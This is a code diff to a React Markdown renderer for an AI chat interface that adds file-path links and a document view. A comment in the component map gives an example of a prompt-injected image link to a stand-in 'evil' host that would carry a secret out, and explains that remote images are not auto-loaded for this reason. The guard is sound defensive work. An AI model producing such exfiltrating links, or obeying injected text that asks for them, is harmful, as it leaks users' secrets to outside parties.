@@ -1,7 +1,9 @@
 import { createContext, memo, useContext, useRef, type ComponentProps } from 'react'
 import ReactMarkdown, { type Components, type ExtraProps } from 'react-markdown'
 import remarkGfm from 'remark-gfm'
+import { fileName, linkedFile, splitPaths } from '@/host-sessions/file-names'
 import { cn } from '@/lib/utils'
+import { FileLink } from './chat-files'
 import { WithCopy } from './copy-action'
 import { folds, plainHtml } from './copying'
 
@@ -47,37 +49,87 @@ function Table({ node, children }: ComponentProps<'table'> & ExtraProps) {
   )
 }
 
-const components: Components = {
-  p: ({ children }) => <p className="leading-relaxed [&:not(:first-child)]:mt-3">{children}</p>,
-  a: ({ children, href }) => (
+/** Marks the whole paths in what is said; those in code and in links are looked at there. */
+function markPaths() {
+  const walk = (parent: Pick<Node, 'children'>) => {
+    parent.children = parent.children.flatMap((n): Node['children'] => {
+      if (n.type === 'element' && !['a', 'code', 'pre'].includes(n.tagName)) walk(n)
+      if (n.type !== 'text') return [n]
+      return splitPaths(n.value).map((p) =>
+        typeof p === 'string' ? { type: 'text', value: p } : { type: 'element', tagName: 'span', properties: { dataPath: p.name, dataLine: p.line }, children: [{ type: 'text', value: p.text }] },
+      )
+    })
+  }
+  return walk
+}
+
+function Path({ node, children }: ComponentProps<'span'> & ExtraProps) {
+  const { dataPath, dataLine } = node?.properties ?? {}
+  if (typeof dataPath !== 'string') return <span>{children}</span>
+  return (
+    <FileLink name={dataPath} line={typeof dataLine === 'number' ? dataLine : undefined}>
+      {children}
+    </FileLink>
+  )
+}
+
+function Code({ children, className }: ComponentProps<'code'>) {
+  if (className) return <code className={`${className} font-mono text-xs`}>{children}</code>
+  const file = typeof children === 'string' ? fileName(children) : null
+  return <code className="rounded bg-surface-2 px-1 py-0.5 font-mono text-[0.85em]">{file ? <FileLink {...file}>{children}</FileLink> : children}</code>
+}
+
+function Anchor({ children, href }: ComponentProps<'a'>) {
+  const file = linkedFile(href)
+  const link = (
     <a href={href} target="_blank" rel="noreferrer" className="text-brand underline underline-offset-2">
       {children}
     </a>
-  ),
+  )
+  if (!file) return link
+  // a name that isn't a file here leads nowhere; what begins with a slash can also be a page of SparkMan
+  return (
+    <FileLink {...file} otherwise={href!.startsWith('/') ? link : children} className="text-brand">
+      {children}
+    </FileLink>
+  )
+}
+
+const components: Components = {
+  p: ({ children }) => <p className="leading-relaxed [&:not(:first-child)]:mt-3">{children}</p>,
+  a: Anchor,
+  span: Path,
   ul: ({ children }) => <ul className="mt-2 list-disc space-y-1 pl-5">{children}</ul>,
   ol: ({ children }) => <ol className="mt-2 list-decimal space-y-1 pl-5">{children}</ol>,
   h1: ({ children }) => <h3 className="mt-4 text-base font-semibold">{children}</h3>,
   h2: ({ children }) => <h3 className="mt-4 text-base font-semibold">{children}</h3>,
   h3: ({ children }) => <h4 className="mt-3 font-semibold">{children}</h4>,
-  code: ({ children, className }) =>
-    className ? <code className={`${className} font-mono text-xs`}>{children}</code> : <code className="rounded bg-surface-2 px-1 py-0.5 font-mono text-[0.85em]">{children}</code>,
+  code: Code,
   pre: Box,
   table: Table,
   // Never auto-load remote images: a prompt-injected ![](https://evil/?d=secret) would leak data.
-  img: ({ src, alt }) => (
-    <a href={typeof src === 'string' ? src : undefined} target="_blank" rel="noreferrer" className="text-brand underline underline-offset-2">
-      [image: {alt || 'link'}]
-    </a>
-  ),
+  img: ({ src, alt }) => <Anchor href={typeof src === 'string' ? src : undefined}>[image: {alt || 'link'}]</Anchor>,
   blockquote: ({ children }) => <blockquote className="mt-3 border-l-2 pl-3 text-muted-foreground">{children}</blockquote>,
 }
 
+/** A file has headings of its own, where an answer in a chat only has parts. */
+const inDocument: Components = {
+  ...components,
+  h1: ({ children }) => <h1 className="mt-8 border-b pb-2 text-2xl font-semibold first:mt-0">{children}</h1>,
+  h2: ({ children }) => <h2 className="mt-8 border-b pb-1.5 text-xl font-semibold first:mt-0">{children}</h2>,
+  h3: ({ children }) => <h3 className="mt-6 text-base font-semibold">{children}</h3>,
+  h4: ({ children }) => <h4 className="mt-5 font-semibold">{children}</h4>,
+  hr: () => <hr className="my-6" />,
+}
+
+const PLUGINS = { remarkPlugins: [remarkGfm], rehypePlugins: [markPaths] }
+
 /** Drawn again only when the text changes: that is most of the work in a long chat. */
-export const Markdown = memo(function Markdown({ text }: { text: string }) {
+export const Markdown = memo(function Markdown({ text, document = false }: { text: string; document?: boolean }) {
   return (
     <div className="text-sm">
       <Source value={text}>
-        <ReactMarkdown remarkPlugins={[remarkGfm]} components={components}>
+        <ReactMarkdown {...PLUGINS} components={document ? inDocument : components}>
           {text}
         </ReactMarkdown>
       </Source>
